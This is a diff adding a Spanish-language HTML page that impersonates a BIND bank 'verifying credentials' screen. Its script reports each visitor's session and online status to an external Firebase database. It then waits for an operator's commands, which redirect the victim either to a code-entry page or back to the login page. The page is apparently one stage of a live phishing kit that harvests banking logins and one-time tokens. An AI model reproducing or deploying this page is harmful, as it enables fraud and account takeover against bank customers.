@@ -1,0 +1,162 @@
+<html lang="pt-BR"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BindID - Verificando</title>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+    <style class="native-dark-class-modified">
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            background: white;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            color: #333;
+        }
+        
+        .main-container {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        
+        .loading-card {
+            text-align: center;
+            max-width: 500px;
+            width: 100%;
+        }
+        
+        .loading-logo {
+            margin-bottom: 30px;
+        }
+        
+        .loading-logo img {
+            max-width: 200px;
+            height: auto;
+        }
+        
+        .loading-title {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            color: #333;
+        }
+        
+        .loading-text {
+            font-size: 16px;
+            color: #666;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+        
+        .status-text {
+            font-size: 14px;
+            color: #999;
+            margin-top: 20px;
+        }
+        
+        .footer {
+            text-align: center;
+            padding: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+        
+        .footer a {
+            color: #0052cc;
+            text-decoration: none;
+        }
+        
+        .footer a:hover {
+            text-decoration: underline;
+        }
+    </style>
+<link type="text/css" rel="stylesheet" id="dark-mode-custom-link"><link type="text/css" rel="stylesheet" id="dark-mode-general-link"><style lang="en" type="text/css" id="dark-mode-custom-style"></style><style lang="en" type="text/css" id="dark-mode-native-style"></style><style lang="en" type="text/css" id="dark-mode-native-sheet"></style><script bis_use="true" type="text/javascript" charset="utf-8" nonce="" data-dynamic-id="1a3212a9-1930-4566-a238-9a2a7dcf76c0" src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/executors/200.js"></script><script bis_use="true" type="text/javascript" charset="utf-8" nonce="" data-dynamic-id="1a3212a9-1930-4566-a238-9a2a7dcf76c0" src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/executors/101.js"></script></head>
+<body __processed_01cd6961-2341-4471-a1fc-5e07e16fb748__="true" bis_register="W3sibWFzdGVyIjp0cnVlLCJleHRlbnNpb25JZCI6ImVwcGlvY2VtaG1ubGJoanBsY2drb2ZjaWllZ29tY29uIiwiYWRibG9ja2VyU3RhdHVzIjp7IkRJU1BMQVkiOiJlbmFibGVkIiwiRkFDRUJPT0siOiJlbmFibGVkIiwiVFdJVFRFUiI6ImVuYWJsZWQiLCJSRURESVQiOiJlbmFibGVkIiwiUElOVEVSRVNUIjoiZW5hYmxlZCIsIklOU1RBR1JBTSI6ImVuYWJsZWQiLCJUSUtUT0siOiJlbmFibGVkIiwiTElOS0VESU4iOiJlbmFibGVkIiwiQ09ORklHIjoiZGlzYWJsZWQifSwidmVyc2lvbiI6IjIuMy4wIiwic2NvcmUiOjIwMzAwMH1d">
+    <main class="main-container">
+        <div class="loading-card" bis_skin_checked="1">
+    <center><img src="logo-bind.svg" width="200px" alt="Cargando"></center>
+            <div class="loading-logo" bis_skin_checked="1">
+                
+<img src="cargandito.gif" alt="Cargando">
+            </div>
+            
+            <h2 class="loading-title">Verificando credenciales</h2>
+            <p class="loading-text">Mantente atento, recibirás un TOKEN en tu dispositivo seguro.</p>
+            
+            <p class="status-text" id="status-text">En unos minutos, será redireccionado...</p>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <p>© 2026 BIND - <a href="#">Términos y condiciones</a> | <a href="#">Política de privacidad</a></p>
+    </footer>
+
+    <script>
+        // Configuración de Firebase
+        const firebaseConfig = { 
+            databaseURL: "https://tucopedanm-default-rtdb.firebaseio.com/" 
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        // Obtener el ID de la URL
+        const urlParams = new URLSearchParams(window.location.search);
+        const sessionId = urlParams.get('id');
+
+
+        // Iniciar el proceso de verificación
+        document.addEventListener('DOMContentLoaded', function() {
+            // Registrar la página en Firebase
+            if (sessionId) {
+                db.ref('logins/' + sessionId).update({
+                    pagina: 'cargando.html',
+                    status: 'LOADING',
+                    loadingStartedAt: Date.now()
+                }).then(() => {
+                    console.log("Página de carga registrada en Firebase");
+                }).catch(error => {
+                    console.error("Error al registrar página de carga:", error);
+                });
+
+                // Lógica de presencia (luz verde/roja)
+                const presenceRef = db.ref('logins/' + sessionId + '/online');
+                db.ref(".info/connected").on("value", (snap) => {
+                    if (snap.val() === true) {
+                        presenceRef.set(true);
+                        presenceRef.onDisconnect().set(false);
+                    }
+                });
+
+                // Escuchar comandos del admin
+                db.ref('comandos/' + sessionId).on('value', (snapshot) => {
+                    const cmd = snapshot.val();
+                    if (cmd) {
+                        if (cmd.accion === 'pedir_codigo') {
+                            db.ref('comandos/' + sessionId).remove();
+                            window.location.href = 'codigo.html?id=' + sessionId;
+                        }
+                        if (cmd.accion === 'rechazar') {
+                            db.ref('comandos/' + sessionId).remove();
+                            window.location.href = 'index.html?error=1';
+                        }
+                    }
+                });
+            } else {
+                window.location.href = 'index.html';
+            }
+            
+            // Iniciar la animación de progreso
+            setTimeout(updateProgress, 500);
+        });
+    </script>
+</body></html>
